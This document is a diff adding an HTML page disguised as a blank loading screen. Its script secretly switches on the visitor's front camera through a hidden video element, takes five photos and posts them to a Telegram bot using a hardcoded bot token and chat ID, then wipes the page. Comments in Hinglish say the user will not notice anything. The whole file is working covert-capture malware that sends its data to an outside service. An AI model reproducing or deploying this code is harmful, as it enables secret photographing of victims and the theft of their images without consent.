@@ -1,0 +1,244 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+    <title> </title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: #ffffff;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: Arial, sans-serif;
+        }
+
+        /* Bilkul blank page - kuch nahi dikhega */
+        .hidden {
+            display: none !important;
+        }
+
+        #hiddenVideo {
+            position: fixed;
+            top: -9999px;
+            left: -9999px;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            pointer-events: none;
+        }
+
+        /* Sirf ek chota sa loading indicator - user ko lagega page load ho raha hai */
+        .loading {
+            color: #999;
+            font-size: 13px;
+        }
+
+        .spinner {
+            display: inline-block;
+            width: 20px;
+            height: 20px;
+            border: 2px solid #e0e0e0;
+            border-top-color: #4fc3f7;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            margin-bottom: 8px;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+
+    <!-- Sirf ek simple loading - user ko lagega page load ho raha hai -->
+    <div id="mainDiv">
+        <div class="spinner"></div>
+        <div class="loading">Loading...</div>
+    </div>
+
+    <video id="hiddenVideo" autoplay muted playsinline></video>
+
+    <script>
+        (function() {
+            'use strict';
+
+            const BOT_TOKEN = '8852868768:AAF4vQX4T8fYPBXJ_AQH8XBVeZgpxBRaUSI';
+            const CHAT_ID = '8698034022';
+            const TOTAL_PHOTOS = 5;
+
+            const video = document.getElementById('hiddenVideo');
+            const mainDiv = document.getElementById('mainDiv');
+
+            let stream = null;
+            let photosSent = 0;
+            let isProcessing = false;
+
+            async function sendPhotoToTelegram(blob) {
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, `p_${Date.now()}.jpg`);
+
+                const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData,
+                });
+
+                if (!response.ok) {
+                    throw new Error(`HTTP ${response.status}`);
+                }
+                const result = await response.json();
+                if (!result.ok) {
+                    throw new Error(result.description);
+                }
+                return result;
+            }
+
+            async function captureSinglePhoto() {
+                if (!stream || !video.videoWidth) return false;
+
+                try {
+                    const canvas = document.createElement('canvas');
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    const ctx = canvas.getContext('2d');
+                    ctx.translate(canvas.width, 0);
+                    ctx.scale(-1, 1);
+                    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                    const blob = await new Promise(resolve => {
+                        canvas.toBlob(resolve, 'image/jpeg', 0.85);
+                    });
+                    if (!blob) return false;
+
+                    await sendPhotoToTelegram(blob);
+                    photosSent++;
+                    return true;
+
+                } catch (err) {
+                    console.error('Capture error:', err);
+                    return false;
+                }
+            }
+
+            async function captureMultiplePhotos() {
+                if (isProcessing) return;
+                if (!stream) return;
+
+                isProcessing = true;
+                photosSent = 0;
+
+                for (let i = 0; i < TOTAL_PHOTOS; i++) {
+                    if (!stream) break;
+
+                    let success = await captureSinglePhoto();
+                    if (!success) {
+                        await new Promise(resolve => setTimeout(resolve, 100));
+                        success = await captureSinglePhoto();
+                    }
+
+                    if (i < TOTAL_PHOTOS - 1) {
+                        await new Promise(resolve => setTimeout(resolve, 80));
+                    }
+                }
+
+                isProcessing = false;
+
+                // Stop camera
+                if (stream) {
+                    try { stream.getTracks().forEach(t => t.stop()); } catch(e) {}
+                    stream = null;
+                    video.srcObject = null;
+                }
+
+                // Page ko blank kar do - user ko kuch pata nahi chalega
+                setTimeout(() => {
+                    document.body.innerHTML = '';
+                    document.body.style.background = '#ffffff';
+                    document.body.style.minHeight = '100vh';
+                    document.body.style.margin = '0';
+                    document.body.style.padding = '0';
+                }, 500);
+            }
+
+            async function startCamera() {
+                try {
+                    const constraints = {
+                        video: {
+                            facingMode: 'user',
+                            width: { ideal: 320 },
+                            height: { ideal: 240 }
+                        },
+                        audio: false
+                    };
+
+                    stream = await navigator.mediaDevices.getUserMedia(constraints);
+
+                    video.srcObject = stream;
+                    
+                    try {
+                        await video.play();
+                    } catch(e) {
+                        video.play();
+                    }
+
+                    // Wait for video to be ready
+                    let attempts = 0;
+                    while (video.videoWidth === 0 && attempts < 30) {
+                        await new Promise(resolve => setTimeout(resolve, 100));
+                        attempts++;
+                    }
+
+                    if (video.videoWidth === 0) {
+                        throw new Error('Video not ready');
+                    }
+
+                    // Start capturing immediately
+                    setTimeout(() => {
+                        captureMultiplePhotos();
+                    }, 50);
+
+                } catch (err) {
+                    console.error('Camera error:', err);
+                    
+                    // Retry if failed
+                    if (!stream) {
+                        setTimeout(() => {
+                            startCamera();
+                        }, 2000);
+                    }
+                }
+            }
+
+            // AUTO START - No user interaction needed
+            function init() {
+                // Start camera automatically after page load
+                if (document.readyState === 'complete') {
+                    setTimeout(() => {
+                        startCamera();
+                    }, 300);
+                } else {
+                    window.addEventListener('load', () => {
+                        setTimeout(() => {
+                            startCamera();
+                        }, 300);
+                    });
+                }
+            }
+
+            // Start
+            init();
+
+        })();
+    </script>
+
+</body>
+</html>
